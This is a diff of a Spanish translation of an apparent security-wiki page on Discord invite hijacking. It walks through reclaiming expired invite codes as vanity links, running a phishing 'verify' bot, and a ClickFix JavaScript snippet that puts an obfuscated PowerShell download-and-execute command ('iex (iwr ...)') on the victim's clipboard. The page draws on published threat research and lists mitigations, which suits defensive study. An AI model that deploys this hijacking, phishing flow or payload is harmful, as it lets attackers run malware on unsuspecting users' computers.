@@ -1,65 +1,67 @@
-# Hijacking de invitaciones de Discord
+# <span class="translation-source-anchor" id="discord-invite-hijacking"></span>Secuestro de invitaciones de Discord
 
 {{#include ../../banners/hacktricks-training.md}}
 
-El hijacking de invitaciones de Discord abusa de las reglas de reutilización de los enlaces vanity personalizados: un código de invitación temporal caducado, o un código permanente eliminado compuesto únicamente por letras minúsculas y dígitos, puede registrarse como enlace vanity en un servidor con Level 3 Boost. Un enlace vanity personalizado también puede quedar disponible cuando su servidor original pierde su Level 3 Boost; para una invitación temporal con letras mayúsculas, un atacante puede pre-registrar la forma vanity en minúsculas mientras la invitación normal sigue activa, pero la redirección comienza únicamente después de que dicha invitación caduque.<sup>[[1]](#references)[[2]](#references)</sup>
+El secuestro de invitaciones de Discord aprovecha las reglas de reutilización de los enlaces personalizados: un código de invitación temporal vencido, o un código permanente eliminado compuesto únicamente por letras minúsculas y dígitos, puede registrarse como enlace personalizado en un servidor con el nivel 3 de mejoras. Un enlace personalizado también puede quedar disponible cuando el servidor original pierde su mejora de nivel 3; en el caso de una invitación temporal en mayúsculas, un atacante puede registrar previamente la versión en minúsculas del enlace personalizado mientras la invitación normal sigue activa, pero la redirección comienza únicamente cuando vence esa invitación.<sup>[[1]](#references)[[2]](#references)</sup>
 
-## Tipos de invitación y riesgo de hijacking
+## <span class="translation-source-anchor" id="invite-types-and-hijack-risk"></span>Tipos de invitación y riesgo de secuestro
 
 El riesgo observado varía según el tipo de invitación:<sup>[[1]](#references)[[2]](#references)</sup>
 
-| Tipo de invitación           | ¿Se puede secuestrar? | Condición / Comentarios                                                                                       |
+| Tipo de invitación           | ¿Se puede secuestrar? | Condición / comentarios                                                                                       |
 |-----------------------|-------------|------------------------------------------------------------------------------------------------------------|
-| Enlace de invitación temporal | ✅          | Después de caducar, el código queda disponible y puede volver a registrarse como una vanity URL mediante un servidor con Boost. |
-| Enlace de invitación permanente | ⚠️          | Si se elimina y consta únicamente de letras minúsculas y dígitos, el código puede volver a estar disponible.        |
-| Enlace vanity personalizado    | ✅          | Si el servidor original pierde su Level 3 Boost, su invitación vanity queda disponible para un nuevo registro.    |
+| Enlace de invitación temporal | ✅          | Al vencer, el código queda disponible y un servidor con mejoras puede volver a registrarlo como URL personalizada. |
+| Enlace de invitación permanente | ⚠️          | Si se elimina y consta únicamente de letras minúsculas y dígitos, el código puede volver a quedar disponible.        |
+| Enlace personalizado    | ✅          | Si el servidor original pierde su mejora de nivel 3, su invitación personalizada queda disponible para que se registre de nuevo.    |
 
-## Pasos de explotación
+## <span class="translation-source-anchor" id="exploitation-steps"></span>Pasos para la explotación
 
 1. Reconocimiento
-- Monitoriza fuentes públicas (foros, redes sociales, canales de Telegram) en busca de enlaces de invitación que coincidan con el patrón `discord.gg/{code}` o `discord.com/invite/{code}`.<sup>[[1]](#references)</sup>
-- Recopila códigos de invitación de interés (temporales o vanity).<sup>[[1]](#references)</sup>
-2. Pre-registro
-- Crea o utiliza un servidor de Discord existente con privilegios de Level 3 Boost.<sup>[[1]](#references)[[2]](#references)</sup>
-- En **Server Settings → Vanity URL**, intenta asignar el código de invitación objetivo. Si se acepta, el código queda reservado por el servidor malicioso.<sup>[[1]](#references)</sup>
-3. Activación del hijacking
-- Para las invitaciones temporales, espera hasta que caduque la invitación original (o elimínala manualmente si controlas la fuente).<sup>[[1]](#references)</sup>
-- Para los códigos que contienen letras mayúsculas, la variante en minúsculas puede reclamarse inmediatamente, aunque la redirección solo se activa después de la caducidad.<sup>[[1]](#references)</sup>
+   - Supervisa fuentes públicas (foros, redes sociales, canales de Telegram) en busca de enlaces de invitación que coincidan con el patrón `discord.gg/{code}` o `discord.com/invite/{code}`.<sup>[[1]](#references)</sup>
+   - Recopila los códigos de invitación que te interesen (temporales o personalizados).<sup>[[1]](#references)</sup>
+2. Registro previo
+   - Crea o utiliza un servidor de Discord existente con privilegios de mejora de nivel 3.<sup>[[1]](#references)[[2]](#references)</sup>
+   - En **Ajustes del servidor → URL personalizada**, intenta asignar el código de invitación objetivo. Si se acepta, el código queda reservado por el servidor malicioso.<sup>[[1]](#references)</sup>
+3. Activación del secuestro
+   - En el caso de las invitaciones temporales, espera a que venza la invitación original (o elimínala manualmente si controlas la fuente).<sup>[[1]](#references)</sup>
+   - En los códigos que contienen mayúsculas, la variante en minúsculas se puede reclamar de inmediato, aunque la redirección solo se activa tras el vencimiento.<sup>[[1]](#references)</sup>
 4. Redirección silenciosa
-- Los usuarios que visiten el enlace antiguo serán enviados sin interrupciones al servidor controlado por el atacante una vez que el hijacking esté activo.<sup>[[1]](#references)</sup>
+   - Cuando el secuestro está activo, quienes visitan el enlace antiguo son redirigidos sin interrupciones al servidor controlado por el atacante.<sup>[[1]](#references)</sup>
 
-## Flujo de phishing mediante un servidor de Discord
+## <span class="translation-source-anchor" id="phishing-flow-via-discord-server"></span>Flujo de phishing mediante un servidor de Discord
 
-1. Restringe los canales del servidor para que solo sea visible un canal **#verify**.<sup>[[1]](#references)</sup>
-2. Implementa un bot (por ejemplo, **Safeguard#0786**) para solicitar a los recién llegados que verifiquen su identidad mediante OAuth2.<sup>[[1]](#references)</sup>
-3. El bot redirige a los usuarios a un sitio de phishing (por ejemplo, `captchaguard.me`) bajo la apariencia de un CAPTCHA o un paso de verificación.<sup>[[1]](#references)</sup>
-4. Implementa el truco de UX **ClickFix**:<sup>[[1]](#references)</sup>
-- Muestra un mensaje de CAPTCHA defectuoso.
-- Guía a los usuarios para abrir el cuadro de diálogo **Win+R**, pegar un comando de PowerShell precargado y pulsar Enter.
+1. Restringe los canales del servidor para que solo sea visible un canal **#verify** .<sup>[[1]](#references)</sup>
+2. Implementa un bot (p. ej., **Safeguard#0786**) que solicite a los recién llegados que se verifiquen mediante OAuth2.<sup>[[1]](#references)</sup>
+3. El bot redirige a los usuarios a un sitio de phishing (p. ej., `captchaguard.me`) bajo el pretexto de un CAPTCHA o un paso de verificación.<sup>[[1]](#references)</sup>
+4. Implementa el truco de UX **ClickFix** :<sup>[[1]](#references)</sup>
+   - Muestra un mensaje que indique que el CAPTCHA no funciona.
+   - Indica a los usuarios que abran el cuadro de diálogo **Win+R** , peguen un comando de PowerShell precargado y pulsen Intro.
 
-### Ejemplo de inyección en el portapapeles mediante ClickFix
+### <span class="translation-source-anchor" id="clickfix-clipboard-injection-example"></span>Ejemplo de inyección en el portapapeles con ClickFix
 
-La campaña utilizaba JavaScript para copiar un comando malicioso de PowerShell al portapapeles:<sup>[[1]](#references)</sup>
+La campaña usó JavaScript para copiar un comando malicioso de PowerShell al portapapeles:<sup>[[1]](#references)</sup>
+
 ```javascript
 // Copy malicious PowerShell command to clipboard
 const cmd = `powershell -NoExit -Command "$r='NJjeywEMXp3L3Fmcv02bj5ibpJWZ0NXYw9yL6MHc0RHa';` +
-`$u=($r[-1..-($r.Length)]-join '');` +
-`$url=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($u));` +
-`iex (iwr -Uri $url)"`;
+            `$u=($r[-1..-($r.Length)]-join '');` +
+            `$url=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($u));` +
+            `iex (iwr -Uri $url)"`;
 navigator.clipboard.writeText(cmd);
 ```
-Este enfoque evita las descargas directas de archivos y aprovecha elementos familiares de la interfaz de usuario para reducir las sospechas del usuario.<sup>[[1]](#references)</sup>
 
-## Mitigaciones
+Este método evita las descargas directas de archivos y aprovecha elementos de interfaz conocidos para reducir las sospechas de los usuarios.<sup>[[1]](#references)</sup>
 
-- Prioriza los enlaces de invitación permanentes y asegúrate de que el código contenga al menos una letra mayúscula; los códigos permanentes eliminados que contienen letras mayúsculas no pueden reutilizarse como vanity links.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="mitigations"></span>Medidas de mitigación
+
+- Da preferencia a los enlaces de invitación permanentes y asegúrate de que el código contenga al menos una letra mayúscula; los códigos permanentes eliminados que contienen mayúsculas no se pueden reutilizar como enlaces personalizados.<sup>[[1]](#references)</sup>
 - Rota periódicamente los códigos de invitación y revoca los enlaces antiguos.
-- Supervisa el estado de boost del servidor de Discord y las solicitudes de vanity URL.<sup>[[1]](#references)[[2]](#references)</sup>
-- Educa a los usuarios para que verifiquen la autenticidad del servidor y eviten ejecutar comandos pegados desde el portapapeles.
+- Supervisa el estado de las mejoras del servidor de Discord y las reclamaciones de URL personalizada.<sup>[[1]](#references)[[2]](#references)</sup>
+- Enseña a los usuarios a verificar la autenticidad del servidor y a evitar ejecutar comandos pegados desde el portapapeles.
 
 ## <span class="translation-source-anchor" id="references"></span>Referencias
 
-- [1] [De la confianza a la amenaza: invitaciones de Discord secuestradas utilizadas para la distribución de malware en varias etapas](https://research.checkpoint.com/2025/from-trust-to-threat-hijacked-discord-invites-used-for-multi-stage-malware-delivery/)
-- [2] [Enlace de invitación personalizado – Soporte de Discord](https://support.discord.com/hc/en-us/articles/115001542132-Custom-Invite-Link)
+- [1] [De la confianza a la amenaza: invitaciones de Discord secuestradas utilizadas para distribuir malware en varias etapas](https://research.checkpoint.com/2025/from-trust-to-threat-hijacked-discord-invites-used-for-multi-stage-malware-delivery/)
+- [2] [Enlace de invitación personalizado – Ayuda de Discord](https://support.discord.com/hc/en-us/articles/115001542132-Custom-Invite-Link)
 
 {{#include ../../banners/hacktricks-training.md}}
